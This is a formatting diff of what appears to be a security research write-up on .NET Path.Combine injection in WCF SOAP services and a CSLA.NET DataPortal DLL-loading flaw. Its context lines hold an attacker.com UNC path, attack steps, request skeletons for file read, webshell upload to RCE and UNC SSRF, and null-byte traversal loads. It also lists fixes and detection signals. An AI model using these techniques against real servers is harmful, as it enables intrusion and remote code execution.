@@ -52,6 +52,7 @@ Path.Combine("C:\\app\\uploads\\", "\\\\attacker.com\\share\\file")
 ### Discovery: Decompiling .NET Assemblies
 
 **Step 1 — Enumerate IIS Application Mappings**
+
 ```
 # C:\Windows\System32\inetsrv\config\applicationHost.config
 # web.config in application roots
@@ -59,29 +60,34 @@ Path.Combine("C:\\app\\uploads\\", "\\\\attacker.com\\share\\file")
 ```
 
 **Step 2 — Locate Implementing Assembly**
+
 ```
 # GET /DataTransferServices/CommonService.svc
 # .svc reveals: Assembly="DataTransferServices", Service="DataTransferServices.CommonService"
 ```
 
 **Step 3 — Enable WSDL Metadata (if disabled)**
+
 ```xml
 <serviceMetadata httpGetEnabled="true" />
 ```
 
 **Step 4 — Retrieve WSDL**
+
 ```
 https://target/DataTransferServices/CommonService.svc?wsdl
 https://target/DataTransferServices/CommonService.svc?singleWsdl
 ```
 
 **Step 5 — Decompile Assembly**
+
 ```
 # Tools: dnSpy, dotPeek, ILSpy, grepWin
 # Search for: Path.Combine(  — where second+ arg traces back to SOAP/HTTP parameter
 ```
 
 **Step 6 — Generate SOAP Requests from WSDL**
+
 ```
 # 1. Parse WSDL: GET /DataTransferServices/CommonService.svc?wsdl
 # 2. ID operation names, namespace URIs, parameter names
@@ -90,6 +96,7 @@ https://target/DataTransferServices/CommonService.svc?singleWsdl
 ```
 
 **Step 7 — Live Debugging with dnSpy**
+
 ```
 # 1. Open target DLL in dnSpy
 # 2. Debug → Attach to Process → select w3wp.exe
@@ -108,6 +115,7 @@ https://target/DataTransferServices/CommonService.svc?singleWsdl
 ### Example Requests
 
 **Arbitrary File Read:**
+
 ```http
 POST /DataTransferServices/CommonService.svc HTTP/1.1
 Host: target.example.com
@@ -124,6 +132,7 @@ SOAPAction: "http://tempuri.org/ICommonService/DownloadFile"
 ```
 
 **Arbitrary File Write (Webshell → RCE):**
+
 ```http
 POST /DataTransferServices/CommonService.svc HTTP/1.1
 Host: target.example.com
@@ -141,6 +150,7 @@ SOAPAction: "http://tempuri.org/ICommonService/UploadFile"
 ```
 
 **UNC Path SSRF:**
+
 ```http
 POST /DataTransferServices/CommonService.svc HTTP/1.1
 Host: target.example.com
@@ -219,6 +229,7 @@ PE DLL renamed `.jpg` (valid `MZ`/`4D5A` PE header) bypasses extension whitelist
 ### Example Requests
 
 **Confirming Path Traversal:**
+
 ```
 POST /api/DataPortal?operation=fetch
 Content-Type: application/octet-stream
@@ -229,6 +240,7 @@ Content-Type: application/octet-stream
 ```
 
 **Loading Traversal DLL:**
+
 ```
 POST /api/DataPortal?operation=fetch
 Content-Type: application/octet-stream
@@ -237,6 +249,7 @@ Content-Type: application/octet-stream
 ```
 
 **Loading Non-.dll via Null-Byte:**
+
 ```
 POST /api/DataPortal?operation=fetch
 Content-Type: application/octet-stream
@@ -248,7 +261,7 @@ Content-Type: application/octet-stream
 **Impact Matrix:**
 
 | Condition | Result |
-|-----------|--------|
+| ----------- | -------- |
 | File upload (`.dll` permitted) + CSLA DataPortal exposed | Full RCE |
 | File upload (non-`.dll` only) + CSLA DataPortal exposed | RCE via null-byte truncation |
 | No file upload but accessible network share | RCE via UNC + null byte |
@@ -293,8 +306,8 @@ Content-Type: application/octet-stream
 - **Variant 1 fix:** Validate input doesn't start with drive letter, UNC `\\`, or path separator before `Path.Combine()`.
 - **Variant 2 fix (CVE-2024-28698):** Upgrade CSLA.NET 8.0+.
 - **Detection signals:**
- - Requests to `.svc` with absolute path strings (`C:\`, `\\`, `/etc/`)
- - Requests to `/api/DataPortal` with `..` or `\` in binary payload
- - `LoadFromAssemblyPath` resolving outside app dir
- - Outbound SMB from `w3wp.exe` to external hosts
- - PE DLL magic (`MZ`/`4D5A`) in uploads with non-executable extensions
+- Requests to `.svc` with absolute path strings (`C:\`, `\\`, `/etc/`)
+- Requests to `/api/DataPortal` with `..` or `\` in binary payload
+- `LoadFromAssemblyPath` resolving outside app dir
+- Outbound SMB from `w3wp.exe` to external hosts
+- PE DLL magic (`MZ`/`4D5A`) in uploads with non-executable extensions
